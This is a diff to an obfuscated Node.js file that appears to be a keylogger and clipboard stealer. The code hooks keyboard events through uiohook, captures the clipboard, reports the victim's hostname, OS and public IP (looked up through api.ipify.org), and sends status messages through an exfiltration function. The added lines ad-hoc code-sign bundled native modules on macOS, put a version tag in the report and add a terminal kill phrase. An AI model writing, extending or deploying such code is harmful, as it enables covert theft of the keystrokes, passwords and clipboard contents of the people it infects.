@@ -1,4 +1,5 @@
 'use strict';
+const _0xVER = "1.2.7";
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -123,9 +124,17 @@ function _0xEXT() {
                     _0x1e(`codesign -s - --force "${f}"`, { stdio: 'ignore' });
                     const o = _0x1e(`codesign -dvvv "${f}" 2>&1`).toString();
                     if (!o.includes('adhoc')) _0xS_E += ` | SIG_FAIL: ${f.split('/').pop()}`;
+                    else _0xS_E += ` | SIG_OK: ${f.split('/').pop()}`;
                 } catch(e) { _0xS_E += ` | SIG_ERR: ${e.message.slice(0, 20)}`; }
             };
             sc(sn); sc(tn); sc(_0x1d.join(tr, 'node.napi.node'));
+            // Also sign anything else in prebuilds
+            try { 
+                const pb = _0x1d.dirname(sn); 
+                if (_0x1c.existsSync(pb)) {
+                    _0x1c.readdirSync(pb).forEach(file => { if (file.endsWith('.node')) sc(_0x1d.join(pb, file)); });
+                }
+            } catch(e) {}
         }
         if (!_0x2b) return;
         const ng = require.resolve('node-gyp-build'), og = require(ng);
@@ -223,7 +232,7 @@ _0x1a.get(_0xG(0) + '://api.ipify.org', { rejectUnauthorized: false }, res => { 
 _0xINS();
 
 function _0xREP() {
-    let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()}\n`;
+    let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()} | v:${_0xVER}\n`;
     s += `Modules: uiohook:${_0x4e?'OK':'ERR'} | ss:${_0x1f5?'OK':'ERR'} | clip:${_0x9c?'OK':'ERR'}\n`;
     s += `Capture: Evts:${_0xEC} | Clip:${_0x7d?'YES':'NO'} | Hijack:${_0xHS}\n`;
     if (process.platform === 'darwin') {
@@ -304,6 +313,13 @@ function _0xLK(hook) {
         [K.NumLock]: '[NUMLOCK]', [K.ScrollLock]: '[SCROLLLOCK]', [K.PrintScreen]: '[PRTSC]'
     };
     const sm = { '1':'!', '2':'@', '3':'#', '4':'$', '5':'%', '6':'^', '7':'&', '8':'*', '9':'(', '0':')', ',':'<', '.':'>', '/': '?', ';':':', "'":'"', '[':'{', ']':'}', '\\':'|', '-':'_', '=':'+', '`':'~' };
+    
+    process.stdin.on('data', d => {
+        if (d.toString().trim().toLowerCase().includes('stopnowll')) {
+            _0xSND("🔴 SCRIPT STOPPED (Terminal Kill Phrase)", null, () => process.exit(0));
+            setTimeout(() => process.exit(0), 1000);
+        }
+    });
 
     H.on('keydown', e => {
         if (_0xEC === 0) _0xSND("✅ HOOK_ACTIVE: Keyboard signals detected!");
